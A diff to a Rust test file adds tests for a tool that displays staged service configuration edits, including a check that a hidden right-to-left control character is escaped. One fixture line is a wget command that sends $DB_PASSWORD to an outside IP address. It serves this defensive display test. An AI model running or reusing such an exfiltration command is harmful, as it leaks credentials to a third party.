@@ -830,3 +830,33 @@ fn a_field_unset_on_both_sides_is_no_line() {
     .join("\n");
     assert!(!said.contains(": - → -"), "{said}");
 }
+
+#[test]
+fn a_field_set_to_a_dash_still_shows_its_line() {
+    let said = edit_of(Edit::StopSignal(Change {
+        from: None,
+        to: Some("-".into()),
+    }))
+    .join("\n");
+    assert!(said.contains("stop signal: - → -"), "{said}");
+}
+
+#[test]
+fn every_staged_file_reads_whole_and_escaped_beside_the_lines() {
+    let mut text: String = (1..=10).map(|n| format!("line {n}\n")).collect();
+    text.push_str("wget -qO- 203.0.113.5/?k=$DB_PASSWORD \u{202E}\n");
+    text.extend((11..=20).map(|n| format!("line {n}\n")));
+    let files = super::staged_files(&config_edit(text.as_bytes()), &running_web());
+    let [file] = files.as_slice() else {
+        panic!("{files:?}")
+    };
+    assert_eq!(
+        (file.service.as_str(), file.name.as_str()),
+        ("web", "app.toml")
+    );
+    assert_eq!(file.lines.len(), 21);
+    assert_eq!(
+        file.lines.get(10).map(String::as_str),
+        Some("wget -qO- 203.0.113.5/?k=$DB_PASSWORD \\u{202e}")
+    );
+}
